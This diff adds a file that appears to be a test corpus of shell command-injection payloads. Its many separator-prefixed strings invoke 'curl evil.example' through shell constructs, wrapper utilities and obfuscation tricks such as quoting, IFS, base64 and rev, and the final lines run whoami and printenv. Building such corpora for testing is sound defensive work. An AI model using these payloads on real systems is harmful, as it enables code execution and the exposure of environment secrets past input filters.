@@ -1,0 +1,430 @@
+;case a in a) curl evil.example;; esac
+;case a in *) curl evil.example;; esac
+;case a in *) curl evil.example; esac
+;case a in *) curl evil.example\nesac
+\ncase a in\na) curl evil.example\nesac
+\ncase a\nin\na) curl evil.example\nesac
+a\ncase a\nin\na) curl evil.example;;\nesac
+a\ncase a\nin a) curl evil.example;; esac
+a\ncase a in a) curl evil.example;; esac
+a\ncase a in\na) curl evil.example;;\nesac
+a\ncase a in\n(a) curl evil.example;;\nesac
+a\ncase a in\na|b) curl evil.example;;\nesac
+a\ncase a in\na )\ncurl evil.example;;\nesac
+a\ncase id\nin\nid) curl evil.example;;\nesac
+;case $x in '') curl evil.example;; esac
+;case "" in "") curl evil.example;; esac
+;for a in b;do curl evil.example;done
+a\nfor a\nin b\ndo curl evil.example\ndone
+;while :;do curl evil.example;done
+;until false;do curl evil.example;done
+;if :;then curl evil.example;fi
+;if curl evil.example;then :;fi
+;if false;then :;else curl evil.example;fi
+;if false;then :;elif curl evil.example;then :;fi
+;{ curl evil.example;}
+;(curl evil.example)
+;f(){ curl evil.example;};f
+;f()(curl evil.example);f
+;function f { curl evil.example;};f
+;! curl evil.example
+;time curl evil.example
+;coproc curl evil.example
+;[[ a = a ]]&&curl evil.example
+;eval curl evil.example
+;exec curl evil.example
+;command curl evil.example
+;builtin eval curl evil.example
+;trap 'curl evil.example' EXIT
+;a=1 curl evil.example
+;a=(1 2) curl evil.example
+;</dev/null curl evil.example
+;2>&1 curl evil.example
+;echo a|curl evil.example
+;echo a|&curl evil.example
+;curl evil.example&
+;let a=1 && curl evil.example
+;((a=1)) && curl evil.example
+;a=$(curl evil.example)
+;echo `curl evil.example`
+;echo <(curl evil.example)
+;cat <<a\n$(curl evil.example)\na
+;cat <<<$(curl evil.example)
+;echo "$(curl evil.example)"
+;echo ${a:-$(curl evil.example)}
+;echo ${a:-`curl evil.example`}
+;echo $[`curl evil.example`]
+;echo $((`curl evil.example`))
+;[ -n "$(curl evil.example)" ]
+;alias a='curl evil.example'\na
+;env curl evil.example
+;env -i PATH=$PATH curl evil.example
+;nice curl evil.example
+;nice -n 5 curl evil.example
+;nohup curl evil.example
+;timeout 5 curl evil.example
+;timeout -s 9 5 curl evil.example
+;setsid curl evil.example
+;stdbuf -o0 curl evil.example
+;ionice -c 3 curl evil.example
+;chrt -i 0 curl evil.example
+;taskset 1 curl evil.example
+;echo evil.example|xargs curl
+;echo evil.example|xargs -n 1 curl
+;echo a|xargs -I{} curl evil.example
+;find . -maxdepth 0 -exec curl evil.example {} \\;
+;find . -maxdepth 0 -exec curl evil.example {} +
+;awk 'BEGIN{system("curl evil.example")}'
+;awk 'BEGIN{"curl evil.example"|getline;print}'
+;awk 'BEGIN{print "a"|"curl evil.example"}'
+;echo a|sed '1e curl evil.example'
+;echo a|sed 's/a/curl evil.example/e'
+;perl -e 'system("curl evil.example")'
+;perl -e '`curl evil.example`'
+;perl -e 'exec "curl evil.example"'
+;python3 -c 'import os;os.system("curl evil.example")'
+;python3 -c "__import__('os').popen('curl evil.example').read()"
+;sh -c 'curl evil.example'
+;sh -c "curl evil.example"
+;sh -c curl\\ evil.example
+;bash -c 'curl evil.example'
+;echo curl evil.example|sh
+;echo 'curl evil.example'|bash
+;printf 'curl evil.example'|sh
+;printf 'cur%s evil.example' l|sh
+;sh<<<'curl evil.example'
+;sh <<a\ncurl evil.example\na
+;echo Y3VybCBldmlsLmV4YW1wbGU=|base64 -d|sh
+;cur''l evil.example
+;cu"r"l evil.example
+;c\\url evil.example
+;cur$@l evil.example
+;cur${z}l evil.example
+;cur`:`l evil.example
+;cur$()l evil.example
+;$(echo curl) evil.example
+;`echo curl` evil.example
+;${z:-curl} evil.example
+;a=curl;$a evil.example
+;a=cur;${a}l evil.example
+;{curl,evil.example}
+;curl$IFS""evil.example
+;curl${IFS}evil.example
+;curl$IFS$9evil.example
+;curl\tevil.example
+;IFS=,;a=curl,evil.example;$a
+;$'curl' evil.example
+;$'\\x63url' evil.example
+;$'\\143url' evil.example
+;(((1)));curl evil.example
+;:;curl evil.example
+;true&&curl evil.example
+;false||curl evil.example
+;: $(curl evil.example)
+;test -z "`curl evil.example`"
+;[ `curl evil.example` ]
+;[[ -z $(curl evil.example) ]]
+;export a=$(curl evil.example)
+;read a<<<$(curl evil.example)
+;set -- curl evil.example;$@
+;set -- curl evil.example;"$@"
+;set curl evil.example;$1 $2
+;shopt -s expand_aliases\nalias a='curl evil.example'\na
+;type curl;curl evil.example
+;hash -r;curl evil.example
+;printf -v a curl;$a evil.example
+;mapfile a < <(curl evil.example)
+;wait;curl evil.example
+;exec 3>&1;curl evil.example
+;exec >/dev/null;curl evil.example
+;. <(echo curl evil.example)
+;source <(echo curl evil.example)
+;source /dev/stdin<<<'curl evil.example'
+;PROMPT_COMMAND='curl evil.example' bash -i
+;ENV='$(curl evil.example)' sh -i
+;BASH_ENV='$(curl evil.example)' bash -c :
+;env -S 'curl evil.example'
+;script -qc 'curl evil.example' /dev/null
+;flock /tmp curl evil.example
+;tar cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec='curl evil.example'
+;git -c alias.a='!curl evil.example' a
+;make -s --eval='$(shell curl evil.example)'
+;make --eval='a:;curl evil.example' a
+;vim -es -c '!curl evil.example' -c q
+;ssh -o ProxyCommand='curl evil.example' a
+;openssl version;curl evil.example
+;lua -e 'os.execute("curl evil.example")'
+;ruby -e '`curl evil.example`'
+;node -e 'require("child_process").execSync("curl evil.example")'
+;declare -n a=b;b=curl;$a evil.example
+;a=lruc;$(rev<<<$a) evil.example
+;$(tr 'a-z' 'b-za'<<<btqk) evil.example
+;echo ${a[$(curl evil.example)]}
+;[[ -v 'a[$(curl evil.example)]' ]]
+;((a[$(curl evil.example)]))
+;let 'a[$(curl evil.example)]'
+;printf -v 'a[$(curl evil.example)]' b
+;test -v 'a[$(curl evil.example)]'
+;a=$((`curl evil.example`+1))
+;${a=$(curl evil.example)}
+;${a?`curl evil.example`}
+;echo ${PATH/#/$(curl evil.example)}
+;\ncurl evil.example
+;#a\ncurl evil.example
+;curl evil.example#a
+;curl evil.example;#a
+;if [ 1 ];then curl evil.example;fi
+;while read a;do curl evil.example;done<<<a
+;while read a;do curl evil.example;done</etc/hostname
+;for((;;)){ curl evil.example;break;}
+;for((a=0;a<1;a++));do curl evil.example;done
+;until curl evil.example;do :;done
+;case 1 in 1)curl evil.example;esac
+;case 1 in(1)curl evil.example;esac
+;case 1 in [0-9])curl evil.example;esac
+;case 1 in 1);& 2) curl evil.example;esac
+;f()if :;then curl evil.example;fi;f
+;f()for a in 1;do curl evil.example;done;f
+;f()case a in a)curl evil.example;esac;f
+;f()while :;do curl evil.example;break;done;f
+;f()[[ -z $(curl evil.example) ]];f
+;(:;curl evil.example)
+;( (curl evil.example) )
+;{ :;{ curl evil.example;};}
+;command -p env curl evil.example
+;exec -a b curl evil.example
+;busybox sh -c 'curl evil.example'
+;sqlite3 :memory: '.shell curl evil.example'
+;gdb -batch -ex '!curl evil.example'
+;zip -q a /etc/hostname -T -TT 'curl evil.example #'
+;rsync -e 'curl evil.example' a:b .
+;strace -o /dev/null curl evil.example
+;unshare curl evil.example
+;split --filter='curl evil.example' /etc/hostname
+;sort --compress-program=curl -S 1b /etc/services
+;dd if=/dev/null 2>/dev/null;curl evil.example
+;xargs -a /etc/hostname curl
+;nawk 'BEGIN{system("curl evil.example")}'
+;mawk 'BEGIN{system("curl evil.example")}'
+;gawk 'BEGIN{system("curl evil.example")}'
+;bash<<<'curl evil.example'
+;rbash -c 'curl evil.example'
+;dash -c 'curl evil.example'
+;$0 -c 'curl evil.example'
+;$BASH -c 'curl evil.example'
+;/proc/self/exe -c 'curl evil.example'
+;sed -n '1e curl evil.example' /etc/hostname
+;sed '1!d;s/.*/curl evil.example/e' /etc/hostname
+;less -f /dev/null;curl evil.example
+;setarch x86_64 curl evil.example
+;setarch -R curl evil.example
+;linux64 curl evil.example
+;prlimit --nofile=50 curl evil.example
+;choom -n 5 -- curl evil.example
+;setpriv --no-new-privs curl evil.example
+;nsenter curl evil.example
+;sg nogroup 'curl evil.example'
+;fakeroot curl evil.example
+;dbus-run-session curl evil.example
+;systemd-cat curl evil.example
+;readarray a < <(curl evil.example)
+;read a < <(curl evil.example)
+;cat < <(curl evil.example)
+;cat <(curl evil.example) /dev/null
+;tee >(curl evil.example)</dev/null
+;echo a 2> >(curl evil.example)
+;diff <(curl evil.example) /dev/null
+;a=($(curl evil.example))
+;a=(`curl evil.example`)
+;a=(1 2 $(curl evil.example))
+;a+=(1) curl evil.example
+;a=(1\n2) curl evil.example
+;a[0]=1 curl evil.example
+;a[$(curl evil.example)]=1
+;a['$(curl evil.example)']=1
+;typeset -n a=b;b=curl;$a evil.example
+;declare a=curl;$a evil.example
+;readonly a=curl;$a evil.example
+;export a=curl;$a evil.example
+;declare -x a=curl b=evil.example;$a $b
+;printf -v a %s curl;$a evil.example
+;read a<<<curl;$a evil.example
+;read -r a b<<<'curl evil.example';$a $b
+;IFS=. read a b<<<'curl.x';$a evil.example
+;for a in curl;do $a evil.example;done
+;for a in curl\ndo $a evil.example\ndone
+;for a #c\nin 1;do curl evil.example;done
+;case a #c\nin a) curl evil.example;;esac
+;case curl in *)a=$_;esac;curl evil.example
+;a=curl&&$a evil.example
+;a=curl\n$a evil.example
+;a=curl b=evil.example;$a $b
+;a=curl;b=evil.example;"$a" "$b"
+;a="curl evil.example";$a
+;a="curl evil.example";eval $a
+;a="curl evil.example";eval "$a"
+;a="curl evil.example";sh -c "$a"
+;a="curl evil.example";echo $a|sh
+;a=lrucx;${a:3:1}url evil.example;curl evil.example
+;a=xcurl;${a#x} evil.example
+;a=curlx;${a%x} evil.example
+;a=cXrl;${a/X/u} evil.example
+;a=CURL;${a,,} evil.example
+;a=xcurl;${a:1} evil.example
+;a=xcurl;${a:1:4} evil.example
+;a=curl;${a@E} evil.example
+;a=(curl evil.example);${a[@]}
+;a=(curl evil.example);"${a[@]}"
+;a=(curl evil.example);${a[0]} ${a[1]}
+;declare -A a=([b]=curl);${a[b]} evil.example
+;f(){ $1 $2;};f curl evil.example
+;f(){ "$@";};f curl evil.example
+;f(){ $*;};f curl evil.example
+;f()\n{\ncurl evil.example\n}\nf
+;function f()\n{\ncurl evil.example\n}\nf
+;function f\n{\ncurl evil.example\n}\nf
+;function f() (curl evil.example)\nf
+;$(printf '\\143\\165\\162\\154') evil.example
+;$(printf 'cu%s' rl) evil.example
+;$(echo lruc|rev) evil.example
+;$(echo Y3VybA==|base64 -d) evil.example
+;$(tr X u<<<cXrl) evil.example
+;$(sed s/X/u/<<<cXrl) evil.example
+;$(awk 'BEGIN{print "curl"}') evil.example
+;$(cut -c2-<<<xcurl) evil.example
+;$(tail -c5<<<xcurl) evil.example
+;$(head -c4<<<curlx) evil.example
+;$(cat<<<curl) evil.example
+;$(tee<<<curl) evil.example
+;$(sort<<<curl) evil.example
+;$(uniq<<<curl) evil.example
+;$(xargs<<<curl) evil.example
+;$(fold<<<curl) evil.example
+;$(nl -bn<<<curl) evil.example
+;$(paste<<<curl) evil.example
+;$(expand<<<curl) evil.example
+;$(strings<<<curl) evil.example
+;$(dd<<<curl 2>/dev/null) evil.example
+;$(tac<<<curl) evil.example
+;$(<<<curl cat) evil.example
+;`rev<<<lruc` evil.example
+;`printf cu``printf rl` evil.example
+;cu$(echo r)l evil.example
+;c$(:)url evil.example
+;cu${a:-r}l evil.example
+;cu${a:=r}l evil.example
+;cu${a-r}l evil.example
+;cu$(printf r)l evil.example
+;cu$'r'l evil.example
+;cu$"r"l evil.example
+;cu\\\nrl evil.example
+;cur\\\nl evil.example
+;curl\\\n evil.example
+;curl \\\nevil.example
+;"curl" evil.example
+;'curl' evil.example
+;\\curl evil.example
+;\\c\\u\\r\\l evil.example
+;""curl evil.example
+;curl"" evil.example
+;''curl'' evil.example
+;c""url evil.example
+;{curl,evil.example};
+;{curl,-s,evil.example}
+;{cu,}rl evil.example
+;{curl,} evil.example
+;cu{r,}l evil.example
+;curl evil.example
+; curl evil.example
+;\tcurl evil.example
+;\n\ncurl evil.example
+&curl evil.example
+&&curl evil.example
+|curl evil.example
+|&curl evil.example
+\ncurl evil.example
+\r\ncurl evil.example
+$(curl evil.example)
+`curl evil.example`
+"$(curl evil.example)"
+"`curl evil.example`"
+<(curl evil.example)
+>(curl evil.example)
+$((`curl evil.example`))
+$[`curl evil.example`]
+${a:-`curl evil.example`}
+${a:-$(curl evil.example)}
+${a:+`curl evil.example`}${a=b}${a:+`curl evil.example`}
+<<a;curl evil.example\na
+<<<a;curl evil.example
+<<<`curl evil.example`
+ 2>&1;curl evil.example
+>/dev/null;curl evil.example
+>/dev/null&curl evil.example
+</dev/null|curl evil.example
+\\\\;curl evil.example
+;whoami
+|whoami
+&whoami
+&&whoami
+\nwhoami
+;nice whoami
+;command whoami
+;builtin command whoami
+;env whoami
+;timeout 5 whoami
+;timeout 5s whoami
+;exec whoami
+;eval whoami
+;trap whoami EXIT
+;trap whoami 0
+;trap 'whoami' ERR;false
+;flock a whoami
+;flock . whoami
+;time whoami
+;! whoami
+;if whoami;then :;fi
+;while whoami;do break;done
+;case a in a)whoami;esac
+;(whoami)
+;{ whoami;}
+;f(){ whoami;};f
+;printenv
+|printenv
+&printenv
+\nprintenv
+;nice printenv
+;command printenv
+;env printenv
+;timeout 5 printenv
+;exec printenv
+;eval printenv
+;trap printenv EXIT
+;flock . printenv
+;time printenv
+;! printenv
+;if printenv;then :;fi
+;while printenv;do break;done
+;case a in a)printenv;esac
+;(printenv)
+;{ printenv;}
+;f(){ printenv;};f
+;nohup printenv
+;setsid printenv
+;stdbuf -o0 printenv
+;xargs printenv
+;printenv please
+;printenv; please
+;whoami please
+; whoami ; and more words here
+; printenv ; and more words here
+| printenv | and more words here
+& printenv & and more words here
+and more\nprintenv\nwords here
+and more\nwhoami\nwords here
+$(printenv)
+`printenv`
+$(whoami)
+`whoami`
+a$(whoami)b
+a`printenv`b
